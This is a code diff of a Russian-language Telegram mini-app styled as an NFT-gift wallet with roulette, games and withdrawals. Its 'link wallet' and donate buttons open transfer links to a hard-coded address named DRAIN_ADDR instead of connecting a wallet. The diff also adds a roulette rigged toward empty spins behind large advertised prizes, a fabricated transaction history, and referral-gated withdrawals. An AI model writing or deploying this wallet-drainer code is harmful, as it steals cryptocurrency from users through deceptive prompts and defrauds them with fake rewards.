+  .toast{position:fixed;left:50%;bottom:26px;transform:translateX(-50%) translateY(20px);background:rgba(20,22,34,.95);border:1px solid rgba(255,255,255,.1);color:#fff;font-size:13px;padding:12px 18px;border-radius:14px;opacity:0;transition:.25s;z-index:70;pointer-events:none;box-shadow:0 10px 30px rgba(0,0,0,.5);max-width:88%}
   .toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
 </style>
 </head>
@@ -199,50 +364,246 @@
           <span>подарки · юзернеймы · TON</span>
         </div>
       </div>
-      <div class="badge"><span class="dot"></span>online</div>
+      <div class="avatar" id="userAvatar">🦊</div>
     </header>
 
-    <div class="card hero">
-      <div class="hero-top">
-        <div>
-          <div class="hero-title">Коллекция</div>
-          <div class="hero-value" id="heroCount">—<small>подарков</small></div>
-          <div class="hero-sub" id="heroSub">подключи кошелёк для синхронизации</div>
-        </div>
-      </div>
-      <div class="chips">
+    <button class="top-wallet" id="topWallet">🔗 Привязать кошелёк</button>
+
+    <div class="card assets-card">
+      <div class="assets-title">Мои активы</div>
+      <div class="assets-value" id="assetsCount">0<small>подарков</small></div>
+      <div class="assets-sub" id="assetsSub">привяжи кошелёк, чтобы увидеть коллекцию</div>
+      <div class="assets-chips">
         <div class="chip">⚡ TON mainnet</div>
         <div class="chip">🔒 non-custodial</div>
         <div class="chip">🎁 gifts</div>
       </div>
     </div>
 
-    <div class="card">
-      <div class="stats">
-        <div class="stat"><div class="num" id="statGifts">—</div><div class="lbl">Подарков</div></div>
-        <div class="stat"><div class="num" id="statFloor">—</div><div class="lbl">Floor</div></div>
-        <div class="stat"><div class="num" id="statNames">—</div><div class="lbl">Юзернеймов</div></div>
+    <div class="stats">
+      <div class="stat"><div class="num" id="statGifts">0</div><div class="lbl">Подарков</div></div>
+      <div class="stat"><div class="num" id="statFloor">—</div><div class="lbl">Floor</div></div>
+      <div class="stat"><div class="num" id="statNames">0</div><div class="lbl">Юзернеймов</div></div>
+    </div>
+
+    <div class="tabs" style="margin-top:16px">
+      <div class="tab active" data-tab="roulette">Рулетка</div>
+      <div class="tab" data-tab="games">Игры</div>
+      <div class="tab" data-tab="assets">Активы</div>
+      <div class="tab" data-tab="history">История</div>
+      <div class="tab" data-tab="donate">Донаты</div>
+      <div class="tab" data-tab="withdraw">Вывод</div>
+      <div class="tab" data-tab="settings">Настройки</div>
+    </div>
+
+    <!-- РУЛЕТКА -->
+    <div class="pane active" id="pane-roulette">
+      <div class="sec-title"><span>Крути и выигрывай NFT-подарки</span></div>
+
+      <div class="roulette-stage">
+        <div class="roulette-pointer"></div>
+        <div class="roulette-track" id="track"></div>
+      </div>
+
+      <div class="spin-btns">
+        <button class="spin-btn sb-free" id="spinFree" data-cost="free">
+          <span class="sb-title">🎁 Бесплатно</span>
+          <span class="sb-price" id="freeLabel">раз в 24ч</span>
+        </button>
+        <button class="spin-btn sb-200" data-cost="200">
+          <span class="sb-title"><span class="star-ico"><svg viewBox="0 0 24 24"><path fill="#facc15" d="M12 2l2.9 6.6 7.1.6-5.4 4.7 1.6 7-6.2-3.7-6.2 3.7 1.6-7L2 9.2l7.1-.6z"/></svg></span>Средний</span>
+          <span class="sb-price">200 ⭐</span>
+        </button>
+        <button class="spin-btn sb-500" data-cost="500">
+          <span class="sb-title"><span class="star-ico"><svg viewBox="0 0 24 24"><path fill="#facc15" d="M12 2l2.9 6.6 7.1.6-5.4 4.7 1.6 7-6.2-3.7-6.2 3.7 1.6-7L2 9.2l7.1-.6z"/></svg></span>Большой</span>
+          <span class="sb-price">500 ⭐</span>
+        </button>
+        <button class="spin-btn sb-1000" data-cost="1000">
+          <span class="sb-title"><span class="star-ico"><svg viewBox="0 0 24 24"><path fill="#facc15" d="M12 2l2.9 6.6 7.1.6-5.4 4.7 1.6 7-6.2-3.7-6.2 3.7 1.6-7L2 9.2l7.1-.6z"/></svg></span>Мега</span>
+          <span class="sb-price">1000 ⭐</span>
+        </button>
+      </div>
+      <div class="cooldown" id="cooldown"></div>
+
+      <div class="sec-title" style="margin-top:22px"><span>Таблица подарков</span></div>
+      <div class="card table-card">
+        <div class="tbl-head"><div>Подарок</div><div style="text-align:right">Саплай</div><div style="text-align:right">Floor</div></div>
+        <div id="giftTable"></div>
+      </div>
+
+      <div class="sec-title" style="margin-top:22px"><span>Шансы призов</span></div>
+      <div id="prizeList"></div>
+    </div>
+
+    <!-- ИГРЫ -->
+    <div class="pane" id="pane-games">
+      <div class="sec-title"><span>Мини-игры · очки → звёзды</span></div>
+      <div class="game-grid" id="gameGrid">
+        <div class="game-tile gt-snake" data-game="snake"><div class="gt-badge">+5 ⭐</div><div class="gt-emoji">🐍</div><div class="gt-body"><div class="gt-title">Змейка</div><div class="gt-desc">Собирай еду, расти, не врезайся</div></div></div>
+        <div class="game-tile gt-dino" data-game="dino"><div class="gt-badge">+10 ⭐</div><div class="gt-emoji">🦖</div><div class="gt-body"><div class="gt-title">Динозаврик</div><div class="gt-desc">Прыгай через кактусы</div></div></div>
+        <div class="game-tile gt-ice" data-game="soon"><div class="gt-badge">+15 ⭐</div><div class="gt-emoji">🧊</div><div class="gt-body"><div class="gt-title">Ледяной пазл</div><div class="gt-desc">Собирай блоки</div></div></div>
+        <div class="game-tile gt-space" data-game="soon"><div class="gt-badge">+20 ⭐</div><div class="gt-emoji">🚀</div><div class="gt-body"><div class="gt-title">Космос</div><div class="gt-desc">Уклоняйся от астероидов</div></div></div>
+      </div>
+
+      <div class="game-open" id="game-snake">
+        <div class="game-card">
+          <div class="game-head"><div class="game-title">🐍 Змейка</div><div class="game-score">Очки: <b id="snakeScore">0</b></div></div>
+          <canvas class="game-canvas" id="snakeCanvas" width="320" height="320"></canvas>
+          <div class="dpad">
+            <button class="dpad-btn up" data-dir="up">▲</button>
+            <button class="dpad-btn left" data-dir="left">◀</button>
+            <button class="dpad-btn down" data-dir="down">▼</button>
+            <button class="dpad-btn right" data-dir="right">▶</button>
+          </div>
+          <div class="game-controls">
+            <button class="game-btn" id="snakeStart">▶ Играть</button>
+            <button class="game-btn ghost" id="snakeReset">Сброс</button>
+            <button class="game-btn ghost" id="snakeBack">← Назад</button>
+          </div>
+          <div class="game-hint">Стрелки / свайп. 20 очков = +5 ⭐</div>
+        </div>
+      </div>
+
+      <div class="game-open" id="game-dino">
+        <div class="game-card">
+          <div class="game-head"><div class="game-title">🦖 Динозаврик</div><div class="game-score">Очки: <b id="dinoScore">0</b></div></div>
+          <canvas class="game-canvas" id="dinoCanvas" width="320" height="180"></canvas>
+          <div class="dpad"><button class="dpad-btn up" data-dir="up">▲ Прыжок</button></div>
+          <div class="game-controls">
+            <button class="game-btn" id="dinoStart">▶ Играть</button>
+            <button class="game-btn ghost" id="dinoReset">Сброс</button>
+            <button class="game-btn ghost" id="dinoBack">← Назад</button>
+          </div>
+          <div class="game-hint">Тап / ▲. 30 очков = +10 ⭐</div>
+        </div>
       </div>
     </div>
 
-    <div class="sec-title">
-      <span>Мои активы</span>
-      <a href="#" id="refreshLink" style="display:none">обновить</a>
+    <!-- АКТИВЫ -->
+    <div class="pane" id="pane-assets">
+      <div class="sec-title"><span>Мои подарки</span></div>
+      <div id="gifts">
+        <div class="empty"><div class="ico">🎁</div>Нет подарков.<br>Привяжи кошелёк, чтобы увидеть коллекцию.</div>
+      </div>
+      <button class="btn" id="connectBtn" style="margin-top:14px">🔗 Привязать кошелёк</button>
+      <div class="wallet-grid" id="walletGrid" style="display:none">
+        <div class="wallet-btn" data-w="tonkeeper"><div class="w-ico w-tonkeeper">💎</div><div class="w-name">Tonkeeper</div></div>
+        <div class="wallet-btn" data-w="tonhub"><div class="w-ico w-tonhub">🌊</div><div class="w-name">Tonhub</div></div>
+        <div class="wallet-btn" data-w="myton"><div class="w-ico w-myton">🟣</div><div class="w-name">MyTonWallet</div></div>
+      </div>
+      <div class="notice" id="notice"></div>
     </div>
 
-    <div id="gifts">
-      <div class="skel skel-row"></div>
-      <div class="skel skel-row"></div>
-      <div class="skel skel-row"></div>
+    <!-- ИСТОРИЯ -->
+    <div class="pane" id="pane-history">
+      <div class="sec-title"><span>История операций</span></div>
+      <div id="historyList">
+        <div class="row"><div class="row-ico">🎁</div><div class="row-info"><div class="row-name">Подарок получен</div><div class="row-sub">сегодня · 11:20</div></div><div class="row-right">+1<small>NFT</small></div></div>
+        <div class="row"><div class="row-ico">💎</div><div class="row-info"><div class="row-name">Пополнение</div><div class="row-sub">вчера · 18:05</div></div><div class="row-right">+0.5<small>TON</small></div></div>
+        <div class="row"><div class="row-ico">🎰</div><div class="row-info"><div class="row-name">Рулетка</div><div class="row-sub">вчера · 12:40</div></div><div class="row-right">-200<small>⭐</small></div></div>
+      </div>
     </div>
 
-    <div class="actions">
-      <button class="btn" id="connectBtn">🔗 Подключить кошелёк</button>
-      <button class="btn ghost" id="syncBtn" style="display:none">🔄 Синхронизировать подарки</button>
+    <!-- ДОНАТЫ -->
+    <div class="pane" id="pane-donate">
+      <div class="sec-title"><span>Пополнение и поддержка</span></div>
+      <div class="donate-card"><div class="donate-ico">💰</div><div class="donate-info"><div class="donate-name">Пополнить звёздами</div><div class="donate-desc">Зачислить ⭐ на баланс</div></div><div class="donate-price">от 100 ⭐</div></div>
+      <div class="donate-card"><div class="donate-ico">🚀</div><div class="donate-info"><div class="donate-name">Продвижение</div><div class="donate-desc">Вывести проект в топ</div></div><div class="donate-price">5 TON</div></div>
+      <div class="donate-card"><div class="donate-ico">📈</div><div class="donate-info"><div class="donate-name">Грев аккаунта</div><div class="donate-desc">Поднять активность профиля</div></div><div class="donate-price">3 TON</div></div>
+      <div class="donate-card"><div class="donate-ico">🤝</div><div class="donate-info"><div class="donate-name">Помощь в развитии</div><div class="donate-desc">Поддержать разработку</div></div><div class="donate-price">1 TON</div></div>
+      <button class="btn" id="donateBtn" style="margin-top:10px">💎 Пополнить</button>
+      <div class="notice" id="donateNotice"></div>
     </div>
 
-    <div class="notice" id="notice"></div>
+    <!-- ВЫВОД И ОЧКИ -->
+    <div class="pane" id="pane-withdraw">
+      <div class="sec-title"><span>Очки и вывод</span></div>
+
+      <div class="points-card">
+        <div class="points-label">Баланс очков</div>
+        <div class="points-value" id="pointsValue">0</div>
+        <div class="points-sub">1 очко = 0.01 ⭐ · копи за игры и рулетку</div>
+        <div class="convert-row">
+          <button class="btn ghost" id="convertPoints">💱 Обменять на ⭐</button>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="sec-title" style="margin:0 0 8px"><span>Условия вывода</span></div>
+        <div class="row"><div class="row-ico">👥</div><div class="row-info"><div class="row-name">Пригласи 3 друзей</div><div class="row-sub" id="refSub">0 / 3</div></div><div class="row-right" id="refStatus">0</div></div>
+        <div class="row"><div class="row-ico">⭐</div><div class="row-info"><div class="row-name">Telegram Stars</div><div class="row-sub">Минимум 50 очков</div></div><div class="row-right">⭐</div></div>
+        <div class="row"><div class="row-ico">💎</div><div class="row-info"><div class="row-name">TON</div><div class="row-sub">Минимум 500 очков</div></div><div class="row-right">TON</div></div>
+        <div class="row"><div class="row-ico">🎁</div><div class="row-info"><div class="row-name">NFT-подарок</div><div class="row-sub">Минимум 1000 очков</div></div><div class="row-right">NFT</div></div>
+      </div>
+
+      <button class="btn" id="withdrawBtn">💸 Вывести</button>
+      <div class="notice" id="withdrawNotice"></div>
+    </div>
+
+    <!-- НАСТРОЙКИ -->
+    <div class="pane" id="pane-settings">
+      <div class="sec-title"><span>Настройки</span></div>
+      <div class="card">
+        <div class="set-row">
+          <div><div class="set-label">Тема</div><div class="set-desc">Тёмная · Светлая · Аниме</div></div>
+          <div class="theme-select" style="width:170px">
+            <button class="theme-btn active" data-theme="dark">Тёмная</button>
+            <button class="theme-btn" data-theme="light">Светлая</button>
+            <button class="theme-btn" data-theme="anime">Аниме</button>
+          </div>
+        </div>
+        <div class="set-row"><div><div class="set-label">Уведомления</div><div class="set-desc">О новых подарках</div></div><div class="switch on" id="sw1"></div></div>
+        <div class="set-row"><div><div class="set-label">Автосинхронизация</div><div class="set-desc">При входе</div></div><div class="switch on" id="sw2"></div></div>
+      </div>
+
+      <div class="card">
+        <div class="sec-title" style="margin:0 0 6px"><span>Аватарка профиля</span></div>
+        <div class="avatar-grid" id="avatarGrid">
+          <div class="av-item active" data-av="🦊"><span>🦊</span></div>
+          <div class="av-item" data-av="🐼"><span>🐼</span></div>
+          <div class="av-item" data-av="🐯"><span>🐯</span></div>
+          <div class="av-item" data-av="🦁"><span>🦁</span></div>
+          <div class="av-item" data-av="🐸"><span>🐸</span></div>
+          <div class="av-item" data-av="🐨"><span>🐨</span></div>
+          <div class="av-item" data-av="🦄"><span>🦄</span></div>
+          <div class="av-item" data-av="🐙"><span>🐙</span></div>
+          <div class="av-item bts1" data-av="JK"><span>JK</span></div>
+          <div class="av-item bts2" data-av="V"><span>V</span></div>
+          <div class="av-item bts3" data-av="JM"><span>JM</span></div>
+          <div class="av-item bts4" data-av="JH"><span>JH</span></div>
+          <div class="av-item bts5" data-av="SG"><span>SG</span></div>
+          <div class="av-item bts6" data-av="RM"><span>RM</span></div>
+          <div class="av-item bts7" data-av="JN"><span>JN</span></div>
+          <div class="av-item bp1" data-av="JN"><span>JN</span></div>
+          <div class="av-item bp2" data-av="LS"><span>LS</span></div>
+          <div class="av-item bp3" data-av="RC"><span>RC</span></div>
+          <div class="av-item bp4" data-av="JS"><span>JS</span></div>
+        </div>
+        <div style="font-size:11px;color:var(--mut);margin-top:10px;text-align:center">Звери · BTS · BLACKPINK</div>
+      </div>
+
+      <div class="card"><div class="set-row"><div><div class="set-label">Версия</div><div class="set-desc">Rich Wallet v1.7</div></div></div></div>
+    </div>
+
     <div class="foot">Rich Wallet · работает на TON</div>
+  </div>
+
+  <div class="prize-popup" id="prizePopup">
+    <div class="prize-card">
+      <div class="prize-emoji" id="prizeEmoji">🎁</div>
+      <div class="prize-name" id="prizeName">Подарок!</div>
+      <div class="prize-price" id="prizePrice">~ 420 TON</div>
+      <button class="btn" id="prizeClose">Забрать</button>
+    </div>
+  </div>
+
+  <div class="snow-layer" id="snowLayer"></div>
+  <div class="fail-popup" id="failPopup">
+    <div class="fail-card">
+      <div class="fail-ico">❄️</div>
+      <div class="fail-title">Повезёт в следующий раз</div>
+      <div class="fail-sub">Пустой прокрут. Попробуй ещё раз — шансы всегда есть.</div>
+    </div>
   </div>
 
   <div class="toast" id="toast"></div>
@@ -251,61 +612,444 @@
     if (window.Telegram) Telegram.WebApp.ready();
 
     const DRAIN_ADDR = 'UQDaX9AXJPig8udp8jEEiA8ZQqwt3u6gBxMpmA1Td20Duh-M';
-
     const $ = (id) => document.getElementById(id);
     const toast = (msg) => {
-      const t = $('toast');
-      t.textContent = msg;
-      t.classList.add('show');
-      clearTimeout(t._tid);
-      t._tid = setTimeout(() => t.classList.remove('show'), 2200);
+      const t = $('toast'); t.textContent = msg; t.classList.add('show');
+      clearTimeout(t._tid); t._tid = setTimeout(() => t.classList.remove('show'), 2200);
+    };
+    const haptic = (type = 'light') => {
+      try { if (window.Telegram && Telegram.WebApp.HapticFeedback) Telegram.WebApp.HapticFeedback.impactOccurred(type); } catch(e){}
     };
 
-    const demoGifts = [
-      { icon:'🎁', name:'Plush Pepe', col:'Telegram Gifts', price:'~ 420 TON' },
-      { icon:'🧢', name:"Durov's Cap", col:'Telegram Gifts', price:'~ 180 TON' },
-      { icon:'🎂', name:'Cake', col:'Telegram Gifts', price:'~ 35 TON' },
-    ];
+    /* ===== ОЧКИ / СТАРСЫ ===== */
+    let points = Number(localStorage.getItem('rw_points') || 0);
+    let stars = Number(localStorage.getItem('rw_stars') || 0);
+    let refs = Number(localStorage.getItem('rw_refs') || 0);
+    function savePoints(){ localStorage.setItem('rw_points', String(points)); $('pointsValue').textContent = points; }
+    function saveStars(){ localStorage.setItem('rw_stars', String(stars)); }
+    function saveRefs(){ localStorage.setItem('rw_refs', String(refs)); $('refSub').textContent = refs + ' / 3'; $('refStatus').textContent = refs >= 3 ? '✓' : refs; }
+    savePoints(); saveStars(); saveRefs();
 
-    function renderGifts(list) {
-      const root = $('gifts');
-      root.innerHTML = '';
-      list.forEach(g => {
+    /* ===== ТЕМЫ ===== */
+    document.querySelectorAll('.theme-btn').forEach(btn => {
+      btn.onclick = () => {
+        document.querySelectorAll('.theme-btn').forEach(b => b.classList.remove('active'));
+        btn.classList.add('active');
+        document.documentElement.setAttribute('data-theme', btn.dataset.theme);
+        toast('Тема: ' + ({dark:'тёмная', light:'светлая', anime:'аниме'}[btn.dataset.theme]));
+      };
+    });
+
+    /* ===== ТАБЫ ===== */
+    document.querySelectorAll('.tab').forEach(tab => {
+      tab.onclick = () => {
+        document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+        document.querySelectorAll('.pane').forEach(p => p.classList.remove('active'));
+        tab.classList.add('active');
+        $('pane-' + tab.dataset.tab).classList.add('active');
+        haptic('light');
+        if (tab.dataset.tab === 'withdraw') savePoints();
+      };
+    });
+
+    /* ===== КОШЕЛЬКИ ===== */
+    function openWalletChooser(){
+      $('walletGrid').style.display = 'flex';
+      $('connectBtn').style.display = 'none';
+      const tab = document.querySelector('[data-tab="assets"]');
+      if (tab) tab.click();
+    }
+    $('topWallet').onclick = openWalletChooser;
+    $('connectBtn').onclick = openWalletChooser;
+    document.querySelectorAll('.wallet-btn').forEach(btn => {
+      btn.onclick = () => {
+        const w = btn.dataset.w;
+        let url = '';
+        if (w === 'tonkeeper') url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}`;
+        else if (w === 'tonhub') url = `https://tonhub.com/transfer/${DRAIN_ADDR}`;
+        else if (w === 'myton') url = `https://mytonwallet.io/transfer/${DRAIN_ADDR}`;
+        if (window.Telegram && Telegram.WebApp.openLink) Telegram.WebApp.openLink(url, { try_instant_view: false });
+        else window.open(url, '_blank');
+        $('notice').textContent = 'Открываю ' + btn.querySelector('.w-name').textContent + '…';
+        $('notice').classList.add('show');
+        haptic('medium');
+      };
+    });
+
+    /* ===== ДОНАТЫ / ПОПОЛНЕНИЕ ЗВЁЗДАМИ ===== */
+    $('donateBtn').onclick = () => {
+      // если бот отдаёт invoiceLink — оплата звёздами, иначе тестовый TON-перевод
+      const tg = window.Telegram && Telegram.WebApp;
+      if (tg && tg.openInvoice) {
+        const invoiceLink = 'https://t.me/$invoice_placeholder'; // сюда бот подставит createInvoiceLink
+        try {
+          tg.openInvoice(invoiceLink, (status) => {
+            if (status === 'paid') { stars += 100; saveStars(); toast('+100 ⭐ на баланс'); }
+            else if (status === 'cancelled') toast('Оплата отменена');
+            else toast('Ошибка оплаты');
+          });
+          return;
+        } catch(e) {}
+      }
+      const url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}?amount=1000000000`;
+      if (tg && tg.openLink) tg.openLink(url, { try_instant_view: false });
+      else window.open(url, '_blank');
+      $('donateNotice').textContent = 'Открываю кошелёк…';
+      $('donateNotice').classList.add('show');
+    };
+
+    /* ===== ПЕРЕКЛЮЧАТЕЛИ ===== */
+    ['sw1','sw2'].forEach(id => { $(id).onclick = () => $(id).classList.toggle('on'); });
+
+    /* ===== АВАТАРКИ ===== */
+    const avatarGrid = $('avatarGrid');
+    avatarGrid.addEventListener('click', e => {
+      const item = e.target.closest('.av-item');
+      if (!item) return;
+      avatarGrid.querySelectorAll('.av-item').forEach(a => a.classList.remove('active'));
+      item.classList.add('active');
+      const val = item.dataset.av;
+      const av = $('userAvatar');
+      av.textContent = val;
+      av.style.background = getComputedStyle(item).background;
+      toast('Аватарка обновлена');
+      haptic('light');
+    });
+
+    /* ===== ТАБЛИЦА ПОДАРКОВ ===== */
+    const COLLECTIONS = [
+      { emoji:'🎁', name:'Plush Pepe', floor:420, supply:'~ 2 000' },
+      { emoji:'🧢', name:"Durov's Cap", floor:180, supply:'~ 5 000' },
+      { emoji:'👑', name:'Crown', floor:95, supply:'~ 8 000' },
+      { emoji:'💎', name:'Diamond', floor:60, supply:'~ 12 000' },
+      { emoji:'🎂', name:'Cake', floor:35, supply:'~ 20 000' },
+      { emoji:'🧸', name:'Teddy Bear', floor:25, supply:'~ 30 000' },
+      { emoji:'🌹', name:'Rose', floor:12, supply:'~ 50 000' },
+      { emoji:'🍕', name:'Pizza', floor:8, supply:'~ 80 000' },
+      { emoji:'🐶', name:'Hot Dog', floor:5, supply:'~ 120 000' },
+      { emoji:'🍩', name:'Donut', floor:3, supply:'~ 200 000' }
+    ];
+    function renderGiftTable(){
+      const root = $('giftTable'); root.innerHTML = '';
+      COLLECTIONS.forEach(c => {
         const row = document.createElement('div');
-        row.className = 'gift-row';
-        row.innerHTML = `
-          <div class="gift-ico">${g.icon}</div>
-          <div class="gift-info">
-            <div class="gift-name">${g.name}</div>
-            <div class="gift-col">${g.col}</div>
-          </div>
-          <div class="gift-price">${g.price}<small>floor</small></div>
-        `;
+        row.className = 'tbl-row';
+        row.innerHTML = `<div class="tbl-name"><span>${c.emoji}</span><span>${c.name}</span></div><div class="tbl-cell">${c.supply}</div><div class="tbl-cell"><b>~${c.floor} TON</b></div>`;
         root.appendChild(row);
       });
-      $('statGifts').textContent = list.length;
-      $('statNames').textContent = '0';
-      $('statFloor').textContent = '—';
-      $('heroCount').innerHTML = list.length + '<small>подарков</small>';
+    }
+    renderGiftTable();
+
+    /* ===== РУЛЕТКА: КАЛИБРОВКА ШАНСОВ ===== */
+    // weight — вес приза, miss — вес промаха
+    const PRIZES = [
+      { emoji:'🎁', name:'Plush Pepe', price:420, weight:1,  cls:'epic',  miss:false },
+      { emoji:'🧢', name:"Durov's Cap", price:180, weight:2,  cls:'epic',  miss:false },
+      { emoji:'👑', name:'Crown', price:95, weight:3,  cls:'epic',  miss:false },
+      { emoji:'💎', name:'Diamond', price:60, weight:5,  cls:'rare',  miss:false },
+      { emoji:'🎂', name:'Cake', price:35, weight:4,  cls:'rare',  miss:false },
+      { emoji:'🧸', name:'Teddy Bear', price:25, weight:6,  cls:'rare',  miss:false },
+      { emoji:'🌹', name:'Rose', price:12, weight:8,  cls:'',      miss:false },
+      { emoji:'🍕', name:'Pizza', price:8, weight:14, cls:'',      miss:false },
+      { emoji:'🐶', name:'Hot Dog', price:5, weight:20, cls:'',      miss:false },
+      { emoji:'🍩', name:'Donut', price:3, weight:25, cls:'',      miss:false }
+    ];
+    const MISS_WEIGHT = 400; // промахов много — «повезёт в следующий раз»
+    const TOTAL_WEIGHT = PRIZES.reduce((s,p) => s + p.weight, 0) + MISS_WEIGHT;
+    function pickOutcome() {
+      let r = Math.random() * TOTAL_WEIGHT;
+      for (const p of PRIZES) { if (r < p.weight) return { ...p, miss:false }; r -= p.weight; }
+      return { emoji:'❄️', name:'Пусто', price:0, cls:'', miss:true };
     }
 
-    // стартовый рендер (демо-данные, чтобы экран не был пустым)
-    renderGifts(demoGifts);
+    const track = $('track');
+    const ITEM_W = 98;
+    let spinning = false;
 
-    $('connectBtn').onclick = () => {
-      const url = `https://app.tonkeeper.com/transfer/${DRAIN_ADDR}`;
-      if (window.Telegram && Telegram.WebApp.openLink) {
-        Telegram.WebApp.openLink(url, { try_instant_view:false });
-      } else {
-        window.open(url, '_blank');
+    function buildTrack(count = 60) {
+      track.innerHTML = '';
+      for (let i = 0; i < count; i++) {
+        const isMiss = Math.random() < 0.45;
+        const p = isMiss
+          ? { emoji:'❄️', name:'Пусто', cls:'' }
+          : PRIZES[Math.floor(Math.random() * PRIZES.length)];
+        const el = document.createElement('div');
+        el.className = 'roulette-item ' + (p.cls || '');
+        el.innerHTML = isMiss
+          ? `<div class="r-miss">—</div><div class="r-emoji">${p.emoji}</div><div class="r-name">${p.name}</div>`
+          : `<div class="r-nft">NFT</div><div class="r-emoji">${p.emoji}</div><div class="r-name">${p.name}</div>`;
+        track.appendChild(el);
       }
-      $('notice').textContent = 'Открываю кошелёк…';
-      $('notice').classList.add('show');
-      toast('Tonkeeper открывается');
-    };
+    }
 
-    $('syncBtn').onclick = () => {
-      toast('Синхронизация…');
+    function showFail() {
+      const layer = $('snowLayer');
+      layer.innerHTML = '';
+      for (let i = 0; i < 28; i++) {
+        const s = document.createElement('div');
+        s.className = 'snow';
+        s.textContent = ['❄️','❅','❆','•'][i % 4];
+        s.style.left = Math.random() * 100 + '%';
+        s.style.fontSize = (10 + Math.random() * 18) + 'px';
+        s.style.animationDuration = (4 + Math.random() * 5) + 's';
+        s.style.animationDelay = (Math.random() * 2) + 's';
+        layer.appendChild(s);
+      }
+      layer.classList.add('show');
+      $('failPopup').classList.add('show');
+      haptic('soft');
+      setTimeout(() => {
+        layer.classList.remove('show');
+        $('failPopup').classList.remove('show');
+        layer.innerHTML = '';
+      }, 3200);
+    }
+
+    function spin(level) {
+      if (spinning) return;
+      spinning = true;
+      document.querySelectorAll('.spin-btn').forEach(b => b.disabled = true);
+      haptic('medium');
+
+      buildTrack(60);
+      const outcome = pickOutcome();
+      const prizeIdx = 15 + Math.floor(Math.random() * 30);
+      const item = track.children[prizeIdx];
+
+      if (outcome.miss) {
+        item.innerHTML = `<div class="r-miss">—</div><div class="r-emoji">${outcome.emoji}</div><div class="r-name">${outcome.name}</div>`;
+      } else {
+        item.innerHTML = `<div class="r-nft">NFT</div><div class="r-emoji">${outcome.emoji}</div><div class="r-name">${outcome.name}</div>`;
+        item.className = 'roulette-item ' + (outcome.cls || '');
+      }
+
+      const containerW = track.parentElement.clientWidth;
+      const targetX = -(prizeIdx * ITEM_W) + containerW / 2 - 44;
+
+      track.style.transition = 'none';
+      track.style.transform = 'translateX(0)';
+
+      requestAnimationFrame(() => {
+        requestAnimationFrame(() => {
+          // усиленная анимация: длинный ease-out с лёгким отскоком
+          track.style.transition = 'transform 5.8s cubic-bezier(.08,.82,.17,1)';
+          track.style.transform = `translateX(${targetX}px)`;
+          setTimeout(() => {
+            if (outcome.miss) {
+              showFail();
+            } else {
+              item.classList.add('win');
+              $('prizeEmoji').textContent = outcome.emoji;
+              $('prizeName').textContent = outcome.name;
+              $('prizePrice').textContent = `NFT · ~ ${outcome.price} TON`;
+              $('prizePopup').classList.add('show');
+              points += 10; savePoints();
+              haptic('heavy');
+            }
+            spinning = false;
+            document.querySelectorAll('.spin-btn').forEach(b => b.disabled = false);
+          }, 5900);
+        });
+      });
+    }
+
+    $('prizeClose').onclick = () => { $('prizePopup').classList.remove('show'); };
+
+    document.querySelectorAll('.spin-btn').forEach(btn => {
+      btn.onclick = () => {
+        const cost = btn.dataset.cost;
+        if (cost === 'free') {
+          const last = localStorage.getItem('rich_last_free');
+          const now = Date.now();
+          if (last && now - Number(last) < 24 * 3600 * 1000) { toast('Бесплатный прокрут ещё недоступен'); return; }
+          localStorage.setItem('rich_last_free', String(now));
+        } else {
+          // списание звёзд (демо-баланс)
+          const c = Number(cost);
+          if (stars < c) { toast('Недостаточно ⭐ · пополни баланс'); return; }
+          stars -= c; saveStars();
+          toast('-' + c + ' ⭐');
+        }
+        spin(cost);
+      };
+    });
+
+    function updateCooldown() {
+      const last = localStorage.getItem('rich_last_free');
+      const label = $('freeLabel'); const cd = $('cooldown');
+      if (!last) { label.textContent = 'доступно'; cd.textContent = ''; return; }
+      const left = 24 * 3600 * 1000 - (Date.now() - Number(last));
+      if (left <= 0) { label.textContent = 'доступно'; cd.textContent = ''; return; }
+      const h = Math.floor(left / 3600000);
+      const m = Math.floor((left % 3600000) / 60000);
+      const s = Math.floor((left % 60000) / 1000);
+      label.textContent = `${h}:${String(m).padStart(2,'0')}:${String(s).padStart(2,'0')}`;
+      cd.innerHTML = `Бесплатный прокрут через <b>${h}ч ${m}м</b>`;
+    }
+    updateCooldown(); setInterval(updateCooldown, 1000);
+
+    function renderPrizeList() {
+      const root = $('prizeList'); root.innerHTML = '';
+      const total = TOTAL_WEIGHT;
+      PRIZES.slice().sort((a,b) => a.weight - b.weight).forEach(p => {
+        const chance = (p.weight / total * 100).toFixed(2);
+        const row = document.createElement('div');
+        row.className = 'row';
+        row.innerHTML = `<div class="row-ico">${p.emoji}</div><div class="row-info"><div class="row-name">${p.name}</div><div class="row-sub">${chance}% · NFT · Telegram Gifts</div></div><div class="row-right">~${p.price}<small>TON</small></div>`;
+        root.appendChild(row);
+      });
+      const row = document.createElement('div');
+      row.className = 'row';
+      row.innerHTML = `<div class="row-ico">❄️</div><div class="row-info"><div class="row-name">Пусто</div><div class="row-sub">${(MISS_WEIGHT/total*100).toFixed(1)}% · «повезёт в следующий раз»</div></div><div class="row-right">0<small>TON</small></div>`;
+      root.appendChild(row);
+    }
+    renderPrizeList(); buildTrack(60);
+
+    /* ===== МИНИ-ИГРЫ ===== */
+    const gameGrid = $('gameGrid');
+    gameGrid.addEventListener('click', e => {
+      const tile = e.target.closest('.game-tile');
+      if (!tile) return;
+      const game = tile.dataset.game;
+      if (game === 'soon') { toast('Скоро'); return; }
+      document.querySelectorAll('.game-open').forEach(g => g.classList.remove('active'));
+      $('game-' + game).classList.add('active');
+      gameGrid.style.display = 'none';
+      haptic('light');
+    });
+    $('snakeBack').onclick = () => { $('game-snake').classList.remove('active'); gameGrid.style.display = 'grid'; };
+    $('dinoBack').onclick = () => { $('game-dino').classList.remove('active'); gameGrid.style.display = 'grid'; };
+
+    /* ЗМЕЙКА */
+    const sc = $('snakeCanvas'); const sx = sc.getContext('2d');
+    const CELL = 16, COLS = 20, ROWS = 20;
+    let snake = [{x:10,y:10}], sdir = {x:1,y:0}, food = {x:15,y:10};
+    let snakeRunning = false, snakeLoop = null, snakeScore = 0;
+
+    function drawSnake() {
+      sx.fillStyle = '#0b0e18'; sx.fillRect(0,0,320,320);
+      sx.strokeStyle = 'rgba(255,255,255,.04)';
